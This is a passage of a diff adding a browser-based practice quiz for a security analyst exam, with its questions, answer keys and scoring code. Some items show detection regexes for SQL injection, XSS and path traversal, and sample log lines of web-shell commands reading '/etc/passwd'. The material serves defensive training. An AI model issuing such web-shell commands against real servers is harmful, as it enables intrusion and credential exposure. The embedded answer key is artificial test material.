+        explanation: "<code>grep</code> isolates failed password lines, <code>awk '{print $11}'</code> pulls the source IP field, <code>sort | uniq -c</code> counts duplicates, and <code>sort -nr | head -n 5</code> outputs the top 5 offenders."
+      },
+      {
+        id: 15,
+        category: "Log Parsing & SOAR",
+        objective: "Obj 1.5 • Process Improvement",
+        filename: "csv_triage.sh",
+        prompt: "What is the purpose of combining <code>cut</code> and <code>sed</code> in this log triage pipeline?",
+        code: `<span class="tok-fn">cut</span> <span class="tok-flag">-d</span><span class="tok-str">','</span> <span class="tok-flag">-f</span><span class="tok-num">1,4</span> alerts.csv | <span class="tok-fn">sed</span> <span class="tok-str">'s/token=[A-Za-z0-9]*/token=[REDACTED]/g'</span>`,
+        options: [
+          "Extracts columns 1 and 4 from the CSV and redacts exposed token values in the output",
+          "Merges four separate CSV files and encrypts column 1 with AES",
+          "Converts a comma-delimited log into an XML schema for firewall import",
+          "Counts how many times the literal word 'token' appears in column 4"
+        ],
+        answer: 0,
+        explanation: "<code>cut -d',' -f1,4</code> selects only the 1st and 4th comma-separated fields. <code>sed 's/.../.../g'</code> performs global pattern replacement to safely redact sensitive session or API tokens before sharing logs."
+      },
+
+      // --- Section 3: Regular Expressions (Regex) (5) ---
+      {
+        id: 16,
+        category: "Regex & Web Attacks",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "match_ipv4.regex",
+        prompt: "Which regular expression correctly matches a standard IPv4 address pattern (four dot-separated 1–3 digit octets) inside raw log text?",
+        code: `<span class="tok-cmt"># Sample log line:</span>
+2026-12-28 WARN Blocked connection from 198.51.100.42 to port 445`,
+        options: [
+          "\\b(?:\\d{1,3}\\.){3}\\d{1,3}\\b",
+          "^[a-fA-F0-9]{32}$",
+          "\\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Z|a-z]{2,}\\b",
+          "(\\.\\./|%2e%2e%2f)"
+        ],
+        answer: 0,
+        explanation: "<code>\\b(?:\\d{1,3}\\.){3}\\d{1,3}\\b</code> matches three groups of 1–3 digits followed by an escaped literal dot (<code>\\.</code>), ending with a fourth 1–3 digit octet inside word boundaries (<code>\\b</code>)."
+      },
+      {
+        id: 17,
+        category: "Regex & Web Attacks",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "match_hash.regex",
+        prompt: "A threat hunter writes this regex to extract indicators of compromise (IOCs) from a threat report. What type of IOC will it match?",
+        code: `<span class="tok-str">\\b[a-fA-F0-9]{64}\\b</span>`,
+        options: [
+          "SHA-256 file hashes (64 hexadecimal characters)",
+          "MD5 file hashes (32 hexadecimal characters)",
+          "IPv4 addresses with optional CIDR subnet masks",
+          "Base64-encoded PowerShell command strings"
+        ],
+        answer: 0,
+        explanation: "<code>[a-fA-F0-9]</code> matches hexadecimal characters, and <code>{64}</code> requires an exact length of 64 characters—the standard length of a SHA-256 digest (MD5 is 32, SHA-1 is 40)."
+      },
+      {
+        id: 18,
+        category: "Regex & Web Attacks",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "match_email.regex",
+        prompt: "What indicator is the following regular expression designed to extract from email gateway logs?",
+        code: `<span class="tok-str">\\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\\.[A-Za-z]{2,}\\b</span>`,
+        options: [
+          "Email addresses (local part, @ symbol, domain name, and TLD)",
+          "Windows UNC network file paths (\\\\server\\share)",
+          "HTTP Basic Authorization headers in Base64 format",
+          "MAC addresses separated by colons or hyphens"
+        ],
+        answer: 0,
+        explanation: "The pattern matches valid local-part characters before <code>@</code>, a domain name with letters/digits/dots/hyphens, an escaped dot (<code>\\.</code>), and a top-level domain of at least two letters."
+      },
+      {
+        id: 19,
+        category: "Regex & Web Attacks",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "detect_sqli.regex",
+        prompt: "A WAF/SIEM engineer deploys the following case-insensitive regex on HTTP query strings. What attack is it detecting?",
+        code: `<span class="tok-str">(?i)('\\s*OR\\s+1=1|UNION\\s+SELECT|--)</span>`,
+        options: [
+          "SQL injection (SQLi) attempts using tautologies, UNION queries, or comment tokens",
+          "Cross-Site Request Forgery (CSRF) token replay attacks",
+          "DNS tunneling over high-entropy TXT records",
+          "SSH brute-force authentication attempts"
+        ],
+        answer: 0,
+        explanation: "<code>(?i)</code> enables case-insensitive matching. The alternation (<code>|</code>) catches classic SQLi payloads such as <code>' OR 1=1</code>, <code>UNION SELECT</code>, and the SQL comment sequence <code>--</code>."
+      },
+      {
+        id: 20,
+        category: "Regex & Web Attacks",
+        objective: "Obj 1.3 • Threat Detection",
+        filename: "detect_web_attacks.regex",
+        prompt: "Which two web application attack patterns are caught by the following combined IDS/WAF regex?",
+        code: `<span class="tok-str">(?i)(&lt;script\\b|\\.\\./|%2e%2e%2f)</span>`,
+        options: [
+          "Cross-Site Scripting (XSS) and Directory Traversal (Path Traversal)",
+          "SQL Injection (SQLi) and XML External Entity (XXE)",
+          "Server-Side Request Forgery (SSRF) and Buffer Overflow",
+          "LDAP Injection and Kerberoasting"
+        ],
+        answer: 0,
+        explanation: "<code>&lt;script\\b</code> catches script-tag-based Cross-Site Scripting (XSS), while <code>\\.\\./</code> and its URL-encoded equivalent <code>%2e%2e%2f</code> detect Directory (Path) Traversal attempts."
+      },
+	  {
+		id: 21,
+		category: "Malicious & Obfuscated",
+		objective: "Obj 1.3 • Threat Detection",
+		filename: "webserveraccess.log",
+		prompt: "An analyst reviewing HTTP access logs notices the following consecutive entries. What does this activity most likely indicate?",
+		code: `203.0.113.45 - - [28/Dec/2026:14:05:12 -0500] "GET /uploads/thumb.php?cmd=whoami HTTP/1.1" 200 18
+203.0.113.45 - - [28/Dec/2026:14:05:19 -0500] "GET /uploads/thumb.php?cmd=cat+/etc/passwd HTTP/1.1" 200 1420`,
+		options: [
+			"Normal thumbnail image caching by a content delivery network (CDN)",
+			"Active exploitation of a web shell placed inside an upload directory to run OS commands",
+			"A failed SQL injection attempt blocked by a web application firewall (WAF)",
+			"A routine health check from an internal load balancer"
+		],
+		answer: 1,
+		explanation: "An executable script (thumb.php) inside an /uploads/ directory receiving OS commands (whoami, cat /etc/passwd) via the ?cmd= query parameter—and returning HTTP 200 OK—is a classic indicator of an active PHP web shell. Analysts should also inspect EDR/process logs for the web server (e.g., apache2, nginx, w3wp.exe) spawning shells."
+	  }
+    ];
+
+    // Category Metadata & Badge Styling
+    const CATEGORY_META = {
+      "All": {
+        label: "All Topics (21)",
+        desc: "Full CS0-004 Blueprint",
+        badgeClass: "bg-cyan-500/10 text-cyan-400 border-cyan-500/30"
+      },
+      "Malicious & Obfuscated": {
+        label: "Malicious & Obfuscated",
+        desc: "PowerShell, LOLBins & Shells",
+        badgeClass: "bg-rose-500/15 text-rose-300 border-rose-500/30"
+      },
+      "Log Parsing & SOAR": {
+        label: "Log Parsing & SOAR",
+        desc: "Python, Pipelines & Safety",
+        badgeClass: "bg-emerald-500/15 text-emerald-300 border-emerald-500/30"
+      },
+      "Regex & Web Attacks": {
+        label: "Regex & Web Attacks",
+        desc: "IOCs, SQLi, XSS & Traversal",
+        badgeClass: "bg-amber-500/15 text-amber-300 border-amber-500/30"
+      }
+    };
+
+    // Quiz State
+    let selectedCategory = "All";
+    let activeQuestions = [];
+    let currentIndex = 0;
+    let score = 0;
+    let answered = false;
+    let categoryStats = {}; // { [cat]: { correct, total } }
+    let missedQuestions = []; // Stores original question objects missed in the current run
+
+    // =========================================================================
+    // INITIALIZATION
+    // =========================================================================
+    function initCategoryFilters() {
+      const container = document.getElementById("category-filters");
+      container.innerHTML = "";
+      Object.keys(CATEGORY_META).forEach(cat => {
+        const count = cat === "All"
+          ? QUESTIONS.length
+          : QUESTIONS.filter(q => q.category === cat).length;
+
+        const btn = document.createElement("button");
+        btn.type = "button";
+        btn.dataset.category = cat;
+        btn.onclick = () => selectCategory(cat);
+        btn.className = "cat-btn text-left p-3.5 rounded-xl border transition-all cursor-pointer flex flex-col gap-0.5";
+        btn.innerHTML = `
+          <div class="flex items-center justify-between gap-2">
+            <span class="text-sm font-semibold">${CATEGORY_META[cat].label}</span>
+            <span class="text-[11px] font-mono opacity-80">${count}</span>
+          </div>
+          <span class="text-[11px] opacity-70 truncate">${CATEGORY_META[cat].desc}</span>
+        `;
+        container.appendChild(btn);
+      });
+      updateCategoryFilterStyles();
+    }
+
+    function selectCategory(cat) {
+      selectedCategory = cat;
+      updateCategoryFilterStyles();
+    }
+
+    function updateCategoryFilterStyles() {
+      document.querySelectorAll(".cat-btn").forEach(btn => {
+        const isSelected = btn.dataset.category === selectedCategory;
+        if (isSelected) {
+          btn.className = "cat-btn text-left p-3.5 rounded-xl border transition-all cursor-pointer flex flex-col gap-0.5 bg-cyan-500/15 border-cyan-400 text-white shadow-md shadow-cyan-500/10";
+        } else {
+          btn.className = "cat-btn text-left p-3.5 rounded-xl border transition-all cursor-pointer flex flex-col gap-0.5 bg-slate-950/60 border-slate-800 text-slate-400 hover:border-slate-600 hover:text-slate-200";
+        }
+      });
+    }
+
+    function shuffleArray(arr) {
+      const copy = [...arr];
+      for (let i = copy.length - 1; i > 0; i--) {
+        const j = Math.floor(Math.random() * (i + 1));
+        [copy[i], copy[j]] = [copy[j], copy[i]];
+      }
+      return copy;
+    }
+
+    // =========================================================================
+    // QUIZ FLOW
+    // =========================================================================
+    function startQuiz(customPool = null) {
+      const shouldShuffle = document.getElementById("shuffle-toggle").checked;
+      let pool = customPool
+        ? [...customPool]
+        : (selectedCategory === "All"
+            ? [...QUESTIONS]
+            : QUESTIONS.filter(q => q.category === selectedCategory));
+
+      if (shouldShuffle) {
+        pool = shuffleArray(pool);
+      }
+
+      // Prepare option order while preserving correct answer reference
+      activeQuestions = pool.map(q => {
+        const indexedOptions = q.options.map((text, idx) => ({
+          text,
+          isCorrect: idx === q.answer
+        }));
+        return {
+          ...q,
+          preparedOptions: shouldShuffle ? shuffleArray(indexedOptions) : indexedOptions
+        };
+      });
+
+      currentIndex = 0;
+      score = 0;
+      answered = false;
+      categoryStats = {};
+      missedQuestions = [];
+
+      document.getElementById("start-screen").classList.add("hidden");
+      document.getElementById("results-screen").classList.add("hidden");
+      document.getElementById("quiz-screen").classList.remove("hidden");
+
+      const scorePill = document.getElementById("header-score-pill");
+      scorePill.classList.remove("hidden");
+      scorePill.classList.add("flex");
+      updateHeaderScore();
+
+      renderQuestion();
+    }
+
+    function retakeQuiz(forceShuffle) {
+      document.getElementById("shuffle-toggle").checked = Boolean(forceShuffle);
+      startQuiz();
+    }
+
+    function retakeMissed() {
+      if (missedQuestions.length === 0) return;
+      startQuiz(missedQuestions);
+    }
+
+    function returnToStart() {
+      document.getElementById("quiz-screen").classList.add("hidden");
+      document.getElementById("results-screen").classList.add("hidden");
+      document.getElementById("start-screen").classList.remove("hidden");
+
+      const scorePill = document.getElementById("header-score-pill");
+      scorePill.classList.add("hidden");
+      scorePill.classList.remove("flex");
+    }
+
+    function updateHeaderScore() {
+      document.getElementById("live-score").textContent = score;
+      document.getElementById("live-total").textContent = activeQuestions.length;
+    }
+
+    function renderQuestion() {
+      answered = false;
+      const q = activeQuestions[currentIndex];
+      const total = activeQuestions.length;
+
+      // Update progress & meta
+      document.getElementById("question-counter").textContent = `Question ${currentIndex + 1} of ${total}`;
+      const progressPct = ((currentIndex) / total) * 100;
+      document.getElementById("progress-bar").style.width = `${progressPct}%`;
+
+      const badge = document.getElementById("category-badge");
+      badge.textContent = q.category;
+      badge.className = `px-2.5 py-0.5 rounded-full text-xs font-semibold border ${CATEGORY_META[q.category].badgeClass}`;
+
+      const objBadge = document.getElementById("objective-badge");
+      objBadge.textContent = q.objective;
+
+      document.getElementById("question-prompt").textContent = q.prompt;
+      document.getElementById("terminal-filename").textContent = q.filename;
+      document.getElementById("code-block").innerHTML = q.code;
+
+      // Reset feedback & navigation
+      document.getElementById("feedback-box").classList.add("hidden");
+      document.getElementById("next-btn").classList.add("hidden");
+      document.getElementById("next-btn").classList.remove("inline-flex");
+      document.getElementById("hint-text").textContent = "Select an option to verify your analysis.";
+      document.getElementById("copy-btn").querySelector("span").textContent = "Copy";
+
+      // Render Options
+      const optionsContainer = document.getElementById("options-container");
+      optionsContainer.innerHTML = "";
+      const letters = ["A", "B", "C", "D"];
+
+      q.preparedOptions.forEach((opt, idx) => {
+        const btn = document.createElement("button");
+        btn.type = "button";
+        btn.onclick = () => selectAnswer(idx);
+        btn.className = "option-btn w-full text-left p-4 rounded-xl border border-slate-700/90 bg-slate-950/50 hover:bg-slate-800/80 hover:border-cyan-500/50 transition-all flex items-start gap-3.5 cursor-pointer group";
+        btn.innerHTML = `
+          <span class="opt-letter w-7 h-7 rounded-lg bg-slate-800 border border-slate-700 text-slate-300 group-hover:border-cyan-500/50 group-hover:text-cyan-300 font-mono text-xs font-bold flex items-center justify-center shrink-0 mt-0.5 transition-colors">
+            ${letters[idx]}
+          </span>
+          <span class="text-sm sm:text-[15px] text-slate-200 leading-snug">${opt.text}</span>
+        `;
+        optionsContainer.appendChild(btn);
+      });
+    }
+
+    function selectAnswer(selectedIdx) {
+      if (answered) return;
+      answered = true;
+
+      const q = activeQuestions[currentIndex];
+      const isCorrect = q.preparedOptions[selectedIdx].isCorrect;
+
+      // Update stats
+      if (!categoryStats[q.category]) {
+        categoryStats[q.category] = { correct: 0, total: 0 };
+      }
+      categoryStats[q.category].total += 1;
+      if (isCorrect) {
+        score += 1;
+        categoryStats[q.category].correct += 1;
+      } else {
+        missedQuestions.push(q);
+      }
+      updateHeaderScore();
+
+      // Advance progress bar to include current question
+      document.getElementById("progress-bar").style.width = `${((currentIndex + 1) / activeQuestions.length) * 100}%`;
+
+      // Highlight options
+      const buttons = document.querySelectorAll(".option-btn");
+      buttons.forEach((btn, idx) => {
+        btn.disabled = true;
+        btn.classList.remove("cursor-pointer", "hover:bg-slate-800/80", "hover:border-cyan-500/50");
+        const opt = q.preparedOptions[idx];
+        const letterEl = btn.querySelector(".opt-letter");
+
+        if (opt.isCorrect) {
+          btn.classList.add("bg-emerald-500/10", "border-emerald-500/70");
+          btn.classList.remove("bg-slate-950/50", "border-slate-700/90");
+          letterEl.className = "opt-letter w-7 h-7 rounded-lg bg-emerald-500 text-slate-950 font-mono text-xs font-bold flex items-center justify-center shrink-0 mt-0.5";
+        } else if (idx === selectedIdx && !isCorrect) {
+          btn.classList.add("bg-rose-500/10", "border-rose-500/70");
+          btn.classList.remove("bg-slate-950/50", "border-slate-700/90");
+          letterEl.className = "opt-letter w-7 h-7 rounded-lg bg-rose-500 text-white font-mono text-xs font-bold flex items-center justify-center shrink-0 mt-0.5";
+        } else {
+          btn.classList.add("opacity-50");
+        }
+      });
+
+      // Show Analyst Explanation
+      const feedbackBox = document.getElementById("feedback-box");
+      const feedbackIcon = document.getElementById("feedback-icon");
+      const feedbackTitle = document.getElementById("feedback-title");
+      const feedbackText = document.getElementById("feedback-text");
+
+      if (isCorrect) {
+        feedbackBox.className = "mt-6 rounded-xl p-4 sm:p-5 border border-emerald-500/40 bg-emerald-500/10 animate-fade-in";
+        feedbackIcon.innerHTML = `<svg class="w-5 h-5 text-emerald-400" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M9 12l2 2 4-4m6 2a9 9 0 11-18 0 9 9 0 0118 0z"/></svg>`;
+        feedbackTitle.textContent = "Correct — Analyst Explanation";
+        feedbackTitle.className = "text-sm sm:text-base font-bold mb-1 text-emerald-300";
+      } else {
+        feedbackBox.className = "mt-6 rounded-xl p-4 sm:p-5 border border-rose-500/40 bg-rose-500/10 animate-fade-in";
+        feedbackIcon.innerHTML = `<svg class="w-5 h-5 text-rose-400" fill="none" stroke="currentColor" stroke-width="2.5" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" d="M10 14l2-2m0 0l2-2m-2 2l-2-2m2 2l2 2m7-2a9 9 0 11-18 0 9 9 0 0118 0z"/></svg>`;
+        feedbackTitle.textContent = "Incorrect — Analyst Explanation";
+        feedbackTitle.className = "text-sm sm:text-base font-bold mb-1 text-rose-300";
+      }
+      feedbackText.innerHTML = q.explanation;
+
+      // Show Next button
+      const nextBtn = document.getElementById("next-btn");
+      const nextLabel = document.getElementById("next-btn-label");
+      nextLabel.textContent = currentIndex === activeQuestions.length - 1 ? "View Results" : "Next Question";
+      nextBtn.classList.remove("hidden");
+      nextBtn.classList.add("inline-flex");
+      document.getElementById("hint-text").textContent = isCorrect ? "Nice catch! Ready for the next snippet?" : "Review the key flags above before continuing.";
+    }
+
+    function nextQuestion() {
+      if (currentIndex < activeQuestions.length - 1) {
+        currentIndex += 1;
+        renderQuestion();
+      } else {
+        showResults();
+      }
+    }
+
+    function showResults() {
+      document.getElementById("quiz-screen").classList.add("hidden");
+      document.getElementById("results-screen").classList.remove("hidden");
+
+      const total = activeQuestions.length;
+      const pct = total > 0 ? Math.round((score / total) * 100) : 0;
+      const passed = pct >= 75;
+
+      document.getElementById("result-score").textContent = `${score} / ${total}`;
+      document.getElementById("result-percent").textContent = `${pct}%`;
+
+      const badge = document.getElementById("readiness-badge");
+      const statusEl = document.getElementById("result-status");
+      const subtitleEl = document.getElementById("results-subtitle");
+
+      if (passed) {
+        badge.className = "inline-flex items-center gap-2 px-4 py-1.5 rounded-full text-xs font-bold uppercase tracking-wider mb-4 border bg-emerald-500/15 text-emerald-300 border-emerald-500/40";
+        badge.textContent = "Pass Ready (75%+ Benchmark)";
+        statusEl.textContent = "Exam Ready";
+        statusEl.className = "text-xl font-bold mt-1.5 text-emerald-400";
+        subtitleEl.textContent = "Strong script triage skills. Keep practicing to lock in your speed for exam day.";
+      } else {
+        badge.className = "inline-flex items-center gap-2 px-4 py-1.5 rounded-full text-xs font-bold uppercase tracking-wider mb-4 border bg-amber-500/15 text-amber-300 border-amber-500/40";
+        badge.textContent = "Needs Review (< 75% Benchmark)";
+        statusEl.textContent = "Keep Practicing";
+        statusEl.className = "text-xl font-bold mt-1.5 text-amber-400";
+        subtitleEl.textContent = "Focus on the categories below and retake the quiz to build your confidence.";
+      }
+
+      // Render Category Breakdown
+      const breakdown = document.getElementById("category-breakdown");
+      breakdown.innerHTML = "";
+      Object.keys(categoryStats).forEach(cat => {
+        const { correct, total: catTotal } = categoryStats[cat];
+        const catPct = Math.round((correct / catTotal) * 100);
+        const barColor = catPct >= 75 ? "bg-emerald-500" : catPct >= 50 ? "bg-amber-500" : "bg-rose-500";
+
+        const row = document.createElement("div");
+        row.className = "bg-slate-950/60 border border-slate-800 rounded-xl p-4";
+        row.innerHTML = `
+          <div class="flex items-center justify-between text-sm mb-2">
+            <span class="font-semibold text-white">${cat}</span>
+            <span class="font-mono text-xs text-slate-300">${correct} / ${catTotal} (${catPct}%)</span>
+          </div>
+          <div class="w-full h-2 bg-slate-800 rounded-full overflow-hidden">
+            <div class="h-full ${barColor} rounded-full transition-all duration-500" style="width: ${catPct}%"></div>
+          </div>
+        `;
+        breakdown.appendChild(row);
+      });
+
+      // Show or hide "Retake Missed" button
+      const retakeMissedBtn = document.getElementById("retake-missed-btn");
+      const retakeMissedLabel = document.getElementById("retake-missed-label");
+      if (missedQuestions.length > 0) {
+        retakeMissedBtn.classList.remove("hidden");
+        retakeMissedBtn.classList.add("inline-flex");
+        retakeMissedLabel.textContent = `Retake Missed (${missedQuestions.length})`;
+      } else {
+        retakeMissedBtn.classList.add("hidden");
+        retakeMissedBtn.classList.remove("inline-flex");
+      }
+    }
+
+    // Copy snippet using execCommand for iframe compatibility
+    function copySnippet() {
+      const text = document.getElementById("code-block").innerText;
+      const textarea = document.createElement("textarea");
+      textarea.value = text;
+      textarea.style.position = "fixed";
+      textarea.style.opacity = "0";
+      document.body.appendChild(textarea);
+      textarea.select();
+      try {
+        document.execCommand("copy");
+        const span = document.getElementById("copy-btn").querySelector("span");
+        span.textContent = "Copied!";
+        setTimeout(() => { span.textContent = "Copy"; }, 1800);
+      } catch (err) {
+        console.error("Copy failed:", err);
+      }
+      document.body.removeChild(textarea);
+    }
+
+    // Initialize UI on load
+    initCategoryFilters();
+  </script>
+</body>
+</html>
